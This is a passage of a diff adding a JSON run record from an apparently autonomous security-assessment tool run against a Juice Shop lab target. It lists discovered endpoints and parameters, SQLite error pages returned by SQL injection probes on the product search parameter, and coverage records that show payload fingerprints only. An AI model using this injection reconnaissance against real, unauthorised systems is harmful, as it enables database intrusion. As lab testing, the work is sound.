+        "fact_id": "FACT-JUICE-EP-641740c3",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/products/1/reviews",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-bb9f4ec8",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/user/login",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-808362f4",
+        "fact_type": "PARAMETER",
+        "subject": "/rest/user/login",
+        "value": "email",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-93bf3f30",
+        "fact_type": "PARAMETER",
+        "subject": "/rest/user/login",
+        "value": "password",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-10967cb0",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/api/Users",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-1bc6d4cb",
+        "fact_type": "PARAMETER",
+        "subject": "/api/Users",
+        "value": "email",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-25e4dcb7",
+        "fact_type": "PARAMETER",
+        "subject": "/api/Users",
+        "value": "password",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-816d9fcc",
+        "fact_type": "PARAMETER",
+        "subject": "/api/Users",
+        "value": "securityQuestion",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-4c096aba",
+        "fact_type": "PARAMETER",
+        "subject": "/api/Users",
+        "value": "securityAnswer",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-be84aab3",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/api/Feedbacks",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-d6b36b83",
+        "fact_type": "PARAMETER",
+        "subject": "/api/Feedbacks",
+        "value": "comment",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-8113d682",
+        "fact_type": "PARAMETER",
+        "subject": "/api/Feedbacks",
+        "value": "rating",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-f2551155",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/continue-code",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-41699fa9",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/continue-code-findIt",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-a8d8d8e1",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/continue-code-findIt/apply/",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-4275200a",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/continue-code-fixIt",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-22b839a3",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/continue-code-fixIt/apply/",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-6f6755df",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/continue-code/apply/",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-0332df57",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/repeat-notification",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-af692eb3",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/web3",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-SERV-709ff6d56edc",
+        "fact_type": "SERVICE",
+        "subject": "lab-juice-shop",
+        "value": "endpoint@/",
+        "confidence": 1.0,
+        "source_observation_id": "OBS-DISC-656b0dfb99844279a72a049236c4ec22",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-ENDP-fda691d8e348",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/",
+        "confidence": 1.0,
+        "source_observation_id": "OBS-DISC-656b0dfb99844279a72a049236c4ec22",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-8c66d1a5",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: near &quot;&#39;%&#39;&quot;: syntax error</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-211f28d8",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.95,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-32e9115f",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "{\"status\":\"success\",\"data\":[]}",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-8d6c940e",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "TESTED_NEGATIVE",
+        "confidence": 0.6,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-e3cd208f",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n}\nh1, h2 {\n  font-size: 22",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-7eae05a2",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.95,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-cfd4bf8a",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n}\nh1, h2 {\n  font-size: 22",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-16c5c3b3",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.95,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-a4e15fac",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n}\nh1, h2 {\n  font-size: 22",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-dc5384e2",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.75,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-8182970f",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: near &quot;ORDER&quot;: syntax error</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n}\nh1, ",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-39c5e807",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.95,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-380a918a",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: near &quot;ORDER&quot;: syntax error</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n}\nh1, ",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-c4352dc7",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.95,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-64c4495b",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: near &quot;UNION&quot;: syntax error</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n}\nh1, ",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-61abb5d2",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.95,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-247e7aaf",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: near &quot;UNION&quot;: syntax error</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n}\nh1, ",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-a2bc99d5",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.95,
+        "source_observation_id": "OBS-VERIF-193469dd",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-FEEDBACK-1e7b9330",
+        "fact_type": "PROBE_FEEDBACK",
+        "subject": "ACTION-PROBE-001",
+        "value": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #55",
+        "confidence": 0.4,
+        "source_observation_id": "OBS-VERIF-59388486",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-PROBE-OUTCOME-34e2df59",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001:/rest/products/search:q",
+        "value": "SIGNAL",
+        "confidence": 0.95,
+        "source_observation_id": "OBS-VERIF-59388486",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-COVERAGE-5af00c5d",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001",
+        "value": "SURFACE_IN_COOLDOWN",
+        "confidence": 1.0,
+        "source_observation_id": "OBS-VERIF-484def69",
+        "source_kind": "DISCOVERY"
+      },
+      {
+        "fact_id": "FACT-COVERAGE-b8b91194",
+        "fact_type": "ACTION_OUTCOME",
+        "subject": "ACTION-PROBE-001",
+        "value": "SURFACE_IN_COOLDOWN",
+        "confidence": 1.0,
+        "source_observation_id": "OBS-VERIF-d1e1f7b6",
+        "source_kind": "DISCOVERY"
+      }
+    ],
+    "previous_actions": [
+      "ACTION-RECON-002",
+      "ACTION-PROBE-001"
+    ],
+    "candidate_attempts": [],
+    "coverage": [
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "1dac35663b71ecb7",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "596c49c7f158e0c1",
+        "attempts": 1,
+        "outcomes": [
+          "TESTED_NEGATIVE"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "07c13ca8acd59989",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "d77e66085cc0ed36",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "c407e10a8608400d",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "80af03fb3692bd89",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "7e5e2c13559ffa35",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "faa45bea2c0a23b5",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "a14c41d4acd8cd9d",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "46cac5b93604f1f7",
+        "attempts": 1,
+        "outcomes": [
+          "SIGNAL"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "83954efbf8d80a4c",
+        "attempts": 0,
+        "outcomes": [
+          "COVERAGE_FAMILY_EXHAUSTED"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "a5e69a9e68a5560c",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "a1e7e5cc771ece99",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "0c1c1ce1a43142fb",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "4f3d0cb1d7d42c62",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "bc7c19fa6a17774c",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "4e28fc692bfef16e",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "f4f5c9d1633fab30",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "d031fa8734415050",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "a72d4c1b72fd4462",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      },
+      {
+        "endpoint": "/rest/products/search",
+        "parameter": "q",
+        "method": "GET",
+        "identity": "anonymous",
+        "family": "SQLI",
+        "payload_fp": "4698c0cd58a4fb2f",
+        "attempts": 0,
+        "outcomes": [
+          "SURFACE_IN_COOLDOWN"
+        ]
+      }
+    ]
+  },
+  "execution": {
+    "run_id": "RUN-DASH-f5c26bf98399419a8b2e0ad38eda5642",
+    "goal": "Cold_Start assessment on lab-juice-shop (autonomous)",
+    "state": "COMPLETED",
+    "mode": "autonomous",
+    "control_mode": "AUTONOMOUS",
+    "execution_scope": "cold_start",
+    "target_id": "lab-juice-shop",
+    "data_origin": "REAL_LAB",
+    "simulated": false,
+    "started_at_utc": "2026-12-29T04:19:56.888371Z",
+    "ended_at_utc": "2026-12-29T04:23:30.939123Z",
+    "duration_ms": 214050,
+    "agents": [
+      {
+        "agent_id": "autonomous-runner",
+        "name": "Autonomous Runner",
+        "role": "Closed-loop orchestrator, safety gate & capability dispatcher",
+        "kind": "orchestrator",
+        "state": "COMPLETED",
+        "is_planned": true,
+        "is_executed": true,
+        "current_step_id": "STEP-f5c26bf9-006",
+        "current_action": "FreeFormProbeExecutor",
+        "started_at_utc": "2026-12-29T04:19:56.888371Z",
+        "ended_at_utc": "2026-12-29T04:23:30.939123Z",
+        "duration_ms": 214050,
+        "tool_call_ids": [
+          "CALL-a11862f318ef",
+          "CALL-63c1fcb53e38",
+          "CALL-dff582f9cdb1",
+          "CALL-704d78c8490c",
+          "CALL-330a264e9880"
+        ],
+        "step_ids": [
+          "STEP-f5c26bf9-001",
+          "STEP-f5c26bf9-002",
+          "STEP-f5c26bf9-003",
+          "STEP-f5c26bf9-004",
+          "STEP-f5c26bf9-005",
+          "STEP-f5c26bf9-006"
+        ],
+        "error": null,
+        "details": {
+          "control_mode": "AUTONOMOUS",
+          "execution_scope": "cold_start"
+        }
+      },
+      {
+        "agent_id": "llm-planner",
+        "name": "LLM Planner",
+        "role": "Observed-state action proposal via LLM provider",
+        "kind": "planner",
+        "state": "NOT_RUN",
+        "is_planned": true,
+        "is_executed": false,
+        "current_step_id": null,
+        "current_action": null,
+        "started_at_utc": null,
+        "ended_at_utc": null,
+        "duration_ms": null,
+        "tool_call_ids": [],
+        "step_ids": [
+          "STEP-f5c26bf9-001",
+          "STEP-f5c26bf9-002",
+          "STEP-f5c26bf9-003",
+          "STEP-f5c26bf9-004",
+          "STEP-f5c26bf9-005"
+        ],
+        "error": null,
+        "details": {
+          "requested_planner": "llm"
+        }
+      }
+    ],
+    "steps": [
+      {
+        "step_id": "STEP-f5c26bf9-001",
+        "decision": null,
+        "review_id": null,
+        "iteration": 1,
+        "agent_id": "autonomous-runner",
+        "phase": "RECON",
+        "action_id": "ACTION-RECON-002",
+        "title": "ACTION-RECON-002 (Iter 1)",
+        "state": "COMPLETED",
+        "is_planned": true,
+        "is_executed": true,
+        "attempt": 1,
+        "depends_on": [],
+        "waiting_for": null,
+        "hypothesis_id": null,
+        "resource_ref": null,
+        "parameter_name": null,
+        "safety_decision": "APPROVED",
+        "safety_reason": "SAFETY_GATE_PASSED",
+        "outcome": "SUCCESS",
+        "started_at_utc": "2026-12-29T04:20:01.411203Z",
+        "ended_at_utc": "2026-12-29T04:20:28.699150Z",
+        "updated_at_utc": "2026-12-29T04:20:28.709053Z",
+        "duration_ms": 42,
+        "tool_call_ids": [
+          "CALL-a11862f318ef"
+        ],
+        "evidence_ids": [
+          "EV-ACTION_RECON_002_SUMMARY-395dbd0a5ecf"
+        ],
+        "finding_ids": [],
+        "error": null
+      },
+      {
+        "step_id": "STEP-f5c26bf9-002",
+        "decision": null,
+        "review_id": null,
+        "iteration": 2,
+        "agent_id": "autonomous-runner",
+        "phase": "RECON",
+        "action_id": "ACTION-PROBE-001",
+        "title": "ACTION-PROBE-001 (Iter 2)",
+        "state": "COMPLETED",
+        "is_planned": true,
+        "is_executed": true,
+        "attempt": 1,
+        "depends_on": [
+          "STEP-f5c26bf9-001"
+        ],
+        "waiting_for": null,
+        "hypothesis_id": null,
+        "resource_ref": "/rest/products/search",
+        "parameter_name": "q",
+        "safety_decision": "APPROVED",
+        "safety_reason": "SAFETY_GATE_PASSED",
+        "outcome": "SUCCESS",
+        "started_at_utc": "2026-12-29T04:20:28.710125Z",
+        "ended_at_utc": "2026-12-29T04:20:53.806282Z",
+        "updated_at_utc": "2026-12-29T04:20:53.868141Z",
+        "duration_ms": 4982,
+        "tool_call_ids": [
+          "CALL-63c1fcb53e38"
+        ],
+        "evidence_ids": [
+          "EV-INTENT-77c38162c21d",
+          "EV-RESULT-8398121243f3",
+          "EV-INTENT-743bad6ceb39",
+          "EV-RESULT-8b52cfd4d55c",
+          "EV-ACTION_PROBE_001_VERIFICATION-05e8219f0c88",
+          "EV-INTENT-9c4988221dff",
+          "EV-RESULT-f04f770f0cfb",
+          "EV-INTENT-e4dec142db3a",
+          "EV-RESULT-c365a90e0e04",
+          "EV-ACTION_PROBE_001_VERIFICATION-97310855aa03",
+          "EV-INTENT-9c66f98ba35d",
+          "EV-RESULT-a6d64eb1910d",
+          "EV-INTENT-66135b0fa325",
+          "EV-RESULT-645d3c19830a",
+          "EV-ACTION_PROBE_001_VERIFICATION-6872d15f1943",
+          "EV-INTENT-bd62a0b8e21e",
+          "EV-RESULT-e3783e7f96b3",
+          "EV-INTENT-6c2455af5fd6",
+          "EV-RESULT-2a254f4a93ca",
